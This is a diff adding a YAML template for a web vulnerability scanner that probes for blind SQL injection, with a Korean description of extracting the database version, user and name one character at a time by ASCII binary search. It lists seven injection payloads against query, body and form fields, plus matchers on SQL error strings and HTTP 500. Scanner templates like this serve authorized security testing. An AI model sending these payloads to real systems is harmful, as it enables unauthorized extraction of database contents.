@@ -1,0 +1,35 @@
+id: sqli-blind-binary-search
+
+info:
+  name: 'Blind SQL Injection — ASCII Binary Search Data Extraction'
+  severity: 'high'
+  description: |
+    ASCII 값 비교와 이진 탐색으로 DB 버전·사용자·DB명을 한 글자씩
+    추출하는 블라인드 SQLi 탐지.
+    응답 크기 또는 내용 차이가 감지되면 취약.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "1 AND ASCII(SUBSTRING(database(),1,1))>64--"
+  - "1 AND ASCII(SUBSTRING(database(),1,1))>96--"
+  - "1 AND ASCII(SUBSTRING(user(),1,1))>64--"
+  - "1 AND LENGTH(database())>0--"
+  - "1 AND IF(LENGTH(database())>0,1,0)--"
+  - "1 AND IF(ASCII(SUBSTRING(database(),1,1))>96,1,0)--"
+  - "1 AND ASCII(SUBSTRING((SELECT table_name FROM information_schema.tables LIMIT 1),1,1))>64--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'ora-'
+      - 'syntax error'
+
+  - type: status
+    status:
+      - 500
